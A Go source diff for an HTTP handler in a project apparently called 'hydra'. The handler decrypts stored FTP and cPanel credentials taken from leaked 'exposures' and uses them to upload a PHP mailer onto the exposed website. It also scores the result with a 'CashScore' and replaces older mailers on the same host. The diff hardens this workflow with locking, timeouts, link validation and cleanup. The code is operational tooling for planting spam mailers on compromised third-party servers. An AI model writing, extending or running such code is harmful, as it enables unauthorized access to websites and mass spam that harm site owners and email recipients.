@@ -1,53 +1,209 @@
 package api
 
 import (
+	"context"
+	"errors"
+	"fmt"
 	"log"
 	"net/http"
 	"net/url"
-	"strconv"
 	"strings"
-
-	"github.com/go-chi/chi/v5"
+	"sync"
+	"time"
 
 	"hydra/internal/mailer"
 	"hydra/internal/score"
 	"hydra/internal/store"
 )
 
+const delaiDepot = 150 * time.Second
+
+// verrouParID serialise les depots concurrents sur un meme hit.
+type verrouParID struct {
+	mu    sync.Mutex
+	entre map[int64]*verrouEntree
+}
+
+type verrouEntree struct {
+	mu   sync.Mutex
+	refs int
+}
+
+func (v *verrouParID) verrouiller(id int64) func() {
+	v.mu.Lock()
+	if v.entre == nil {
+		v.entre = make(map[int64]*verrouEntree)
+	}
+	e := v.entre[id]
+	if e == nil {
+		e = &verrouEntree{}
+		v.entre[id] = e
+	}
+	e.refs++
+	v.mu.Unlock()
+
+	e.mu.Lock()
+	return func() {
+		e.mu.Unlock()
+		v.mu.Lock()
+		e.refs--
+		if e.refs == 0 {
+			delete(v.entre, id)
+		}
+		v.mu.Unlock()
+	}
+}
+
+func parseVecteur(methode string) (vecteur, page string) {
+	vecteur, page, _ = strings.Cut(methode, ":")
+	return strings.TrimSpace(vecteur), strings.TrimSpace(page)
+}
+
+func vecteurConnu(vecteur string) bool {
+	switch vecteur {
+	case "ftp", "cpanel", "formulaire":
+		return true
+	}
+	return false
+}
+
+func secretInteressant(nom string) bool {
+	for _, prefixe := range []string{"FTP_HOST", "FTP_SERVER", "FTP_USER", "FTP_LOGIN", "FTP_PASS",
+		"CPANEL_HOST", "CPANEL_SERVER", "CPANEL_USER", "CPANEL_LOGIN", "CPANEL_PASS"} {
+		if strings.HasPrefix(nom, prefixe) {
+			return true
+		}
+	}
+	return false
+}
+
+func hoteConnu(candidat string, hotes ...string) bool {
+	candidat = strings.ToLower(strings.TrimSuffix(candidat, "."))
+	for _, h := range hotes {
+		h = strings.ToLower(strings.TrimSuffix(h, "."))
+		if h == "" {
+			continue
+		}
+		if candidat == h || strings.HasSuffix(candidat, "."+h) || strings.HasSuffix(h, "."+candidat) {
+			return true
+		}
+	}
+	return false
+}
+
+func validerLien(lien string, hotes ...string) (string, error) {
+	lien = strings.TrimSpace(lien)
+	if lien == "" {
+		return "", errors.New("lien vide")
+	}
+	analyse, err := url.Parse(lien)
+	if err != nil {
+		return "", fmt.Errorf("lien illisible: %w", err)
+	}
+	if analyse.Scheme != "http" && analyse.Scheme != "https" {
+		return "", fmt.Errorf("schema inattendu %q", analyse.Scheme)
+	}
+	if analyse.Hostname() == "" {
+		return "", errors.New("lien sans hote")
+	}
+	if analyse.Path == "" || analyse.Path == "/" {
+		return "", errors.New("lien sans chemin")
+	}
+	if !hoteConnu(analyse.Hostname(), hotes...) {
+		return "", fmt.Errorf("lien hors hote (%s)", analyse.Hostname())
+	}
+	return analyse.Path, nil
+}
+
+// supprimerPreuve retire un fichier depose, selon le vecteur qui l'a depose.
+func (s *Server) supprimerPreuve(preuve store.Hit, preuves, preuvesCpanel mailer.Preuves) {
+	if preuve.Vuln != "mailer-php" || preuve.SecretRedacted == "" {
+		return
+	}
+	vecteur, _ := parseVecteur(preuve.Method)
+	chemin := preuve.Path
+	if u, err := url.Parse(preuve.SecretRedacted); err == nil && u.Path != "" {
+		chemin = u.Path
+	}
+	if chemin == "" {
+		log.Printf("mailer: nettoyage impossible, preuve %d sans chemin", preuve.ID)
+		return
+	}
+
+	switch vecteur {
+	case "ftp":
+		mailer.Supprimer(preuves, chemin)
+	case "cpanel":
+		mailer.SupprimerCPanel(preuvesCpanel, chemin)
+	case "formulaire":
+		mailer.SupprimerFormulaire(preuve.SecretRedacted)
+	default:
+		log.Printf("mailer: vecteur d'origine inconnu %q pour la preuve %d", vecteur, preuve.ID)
+	}
+}
+
+// mailerPrecedent retrouve le depot existant sur cet hote, avant ecrasement par l'upsert.
+func (s *Server) mailerPrecedent(ctx context.Context, proprietaire int64, host string) (store.Hit, bool) {
+	existants, err := s.store.Hits(ctx, proprietaire, "php-mailer", "", host, 20)
+	if err != nil {
+		return store.Hit{}, false
+	}
+	for _, existant := range existants {
+		if existant.Host == host && existant.Vuln == "mailer-php" && existant.SecretRedacted != "" {
+			return existant, true
+		}
+	}
+	return store.Hit{}, false
+}
+
 // handleHitMailer dépose un mailer sur l'hôte de la preuve, via les identifiants
 // FTP présents dans la même exposition.
 func (s *Server) handleHitMailer(w http.ResponseWriter, r *http.Request) {
-	proprietaire := ownerID(currentUser(r.Context()))
-	id, err := strconv.ParseInt(chi.URLParam(r, "id"), 10, 64)
+	utilisateur := currentUser(r.Context())
+	proprietaire := ownerID(utilisateur)
+	id, err := pathID(r)
 	if err != nil {
 		writeError(w, http.StatusBadRequest, errInvalidID.Error())
 		return
 	}
+
+	liberer := s.verrous.verrouiller(id)
+	defer liberer()
+
 	hit, err := s.store.HitByID(r.Context(), id, proprietaire)
 	if err != nil {
 		writeError(w, http.StatusNotFound, "preuve introuvable")
 		return
 	}
-	freres, err := s.store.Hits(r.Context(), proprietaire, "", "", hit.Host, 500)
+
+	freres, err := s.store.HitsByCrack(r.Context(), proprietaire, hit.CrackID, hit.Host)
 	if err != nil {
 		writeError(w, http.StatusInternalServerError, cleanMessage(err))
 		return
 	}
-	var hote, utilisateur, secret, hoteCpanel, utilisateurCpanel, secretCpanel string
+
+	var (
+		hote, utilisateurFTP, secret                string
+		hoteCpanel, utilisateurCpanel, secretCpanel string
+		pertinents, illisibles                      int
+	)
 	for _, frere := range freres {
-		if frere.CrackID != hit.CrackID {
+		nom, _, _ := strings.Cut(frere.SecretRedacted, "=")
+		if !secretInteressant(nom) {
 			continue
 		}
-		nom, _, _ := strings.Cut(frere.SecretRedacted, "=")
+		pertinents++
 		valeur, err := s.store.Decrypt(frere.SecretEnc)
 		if err != nil || valeur == "" {
+			illisibles++
+			log.Printf("mailer: secret %s illisible (hit %d): %v", nom, frere.ID, err)
 			continue
 		}
 		switch {
 		case strings.HasPrefix(nom, "FTP_HOST"), strings.HasPrefix(nom, "FTP_SERVER"):
 			hote = valeur
 		case strings.HasPrefix(nom, "FTP_USER"), strings.HasPrefix(nom, "FTP_LOGIN"):
-			utilisateur = valeur
+			utilisateurFTP = valeur
 		case strings.HasPrefix(nom, "FTP_PASS"):
 			secret = valeur
 		case strings.HasPrefix(nom, "CPANEL_HOST"), strings.HasPrefix(nom, "CPANEL_SERVER"):
@@ -58,20 +214,17 @@ func (s *Server) handleHitMailer(w http.ResponseWriter, r *http.Request) {
 			secretCpanel = valeur
 		}
 	}
-	preuves := mailer.Preuves{Hote: hote, Utilisateur: utilisateur, Secret: secret}
+
+	preuves := mailer.Preuves{Hote: hote, Utilisateur: utilisateurFTP, Secret: secret}
 	preuvesCpanel := mailer.Preuves{Hote: hoteCpanel, Utilisateur: utilisateurCpanel, Secret: secretCpanel}
-	ancien := ""
-	if hit.Vuln == "mailer-php" && hit.Path != "" {
-		ancien = hit.Path
-	}
-	log.Printf("mailer: depot vers %s", hit.Host)
-	vecteur, page := hit.Method, ""
-	if valeur, reste, ok := strings.Cut(hit.Method, ":"); ok {
-		vecteur, page = valeur, reste
+
+	vecteur, page := parseVecteur(hit.Method)
+	if !vecteurConnu(vecteur) {
+		vecteur, page = "", ""
 	}
 	if vecteur == "" {
 		switch {
-		case hote != "" && utilisateur != "" && secret != "":
+		case hote != "" && utilisateurFTP != "" && secret != "":
 			vecteur = "ftp"
 		case hoteCpanel != "" && utilisateurCpanel != "" && secretCpanel != "":
 			vecteur = "cpanel"
@@ -82,46 +235,74 @@ func (s *Server) handleHitMailer(w http.ResponseWriter, r *http.Request) {
 	if vecteur == "formulaire" && page == "" {
 		page = hit.Path
 	}
-	var lien string
-	switch vecteur {
-	case "ftp":
-		lien, err = mailer.Deployer(r.Context(), hit.Host, preuves)
-	case "cpanel":
-		lien, err = mailer.DeployerCPanel(r.Context(), hit.Host, preuvesCpanel)
-	case "formulaire":
-		lien, err = mailer.DeployerFormulaire(r.Context(), hit.Host, page)
-	default:
+	if vecteur == "formulaire" && page == "" {
+		writeError(w, http.StatusConflict, "page de depot inconnue")
+		return
+	}
+	if vecteur == "" {
+		if pertinents > 0 && illisibles > 0 {
+			writeError(w, http.StatusInternalServerError, "identifiants presents mais illisibles")
+			return
+		}
 		writeError(w, http.StatusConflict, "aucun vecteur disponible dans cette exposition")
 		return
 	}
+
 	methode := vecteur
 	if vecteur == "formulaire" {
 		methode = "formulaire:" + page
+	}
+
+	ancien, aUnAncien := s.mailerPrecedent(r.Context(), proprietaire, hit.Host)
+
+	log.Printf("mailer: depot vers %s via %s", hit.Host, methode)
+
+	ctxDepot, annuler := context.WithTimeout(r.Context(), delaiDepot)
+	defer annuler()
+
+	var lien string
+	switch vecteur {
+	case "ftp":
+		lien, err = mailer.Deployer(ctxDepot, hit.Host, preuves)
+	case "cpanel":
+		lien, err = mailer.DeployerCPanel(ctxDepot, hit.Host, preuvesCpanel)
+	case "formulaire":
+		lien, err = mailer.DeployerFormulaire(ctxDepot, hit.Host, page)
 	}
 	if err != nil {
 		writeError(w, http.StatusBadGateway, cleanMessage(err))
 		return
 	}
+
+	chemin, err := validerLien(lien, hit.Host, hote, hoteCpanel)
+	if err != nil {
+		log.Printf("mailer: lien rejete %q: %v", lien, err)
+		s.supprimerPreuve(store.Hit{Vuln: "mailer-php", Method: methode, SecretRedacted: lien}, preuves, preuvesCpanel)
+		writeError(w, http.StatusBadGateway, "depot invalide: "+cleanMessage(err))
+		return
+	}
 	log.Printf("mailer: depot rendu %s", lien)
-	analyse, _ := url.Parse(lien)
-	log.Printf("mailer: upsert")
+
 	rating := score.Score("mailer-php", "php-mailer", 1)
-	preuve, err := s.store.UpsertHit(r.Context(), store.Hit{CrackID: hit.CrackID, UserID: hit.UserID, Host: hit.Host, Path: analyse.Path,
+	preuve, err := s.store.UpsertHit(r.Context(), store.Hit{
+		CrackID: hit.CrackID, UserID: hit.UserID, Host: hit.Host, Path: chemin,
 		Vuln: "mailer-php", Service: "php-mailer", SecretRedacted: lien,
 		SecretHash: s.store.Fingerprint("mailer\x00" + hit.Host), Status: "valid",
-		Points: rating.Points, CashScore: rating.Priority, Method: methode})
+		Points: rating.Points, CashScore: rating.Priority, Method: methode,
+	})
 	if err != nil {
+		log.Printf("mailer: upsert echoue, compensation de %s", lien)
+		s.supprimerPreuve(store.Hit{Vuln: "mailer-php", Method: methode, SecretRedacted: lien, Path: chemin}, preuves, preuvesCpanel)
 		writeError(w, http.StatusInternalServerError, cleanMessage(err))
 		return
 	}
 	log.Printf("mailer: upsert rendu %d", preuve.ID)
-	if ancien != "" && ancien != analyse.Path {
-		mailer.Supprimer(preuves, ancien)
-		mailer.SupprimerCPanel(preuvesCpanel, ancien)
-		if vecteur == "formulaire" {
-			mailer.SupprimerFormulaire(hit.SecretRedacted)
-		}
+
+	if aUnAncien && ancien.SecretRedacted != lien {
+		s.supprimerPreuve(ancien, preuves, preuvesCpanel)
 	}
+
+	_ = s.store.Audit(r.Context(), utilisateur.ID, "mailer.depot", hit.Host, `{"methode":"`+methode+`"}`)
 	writeJSON(w, http.StatusCreated, map[string]any{"hit": preuve, "lien": lien})
 }
 
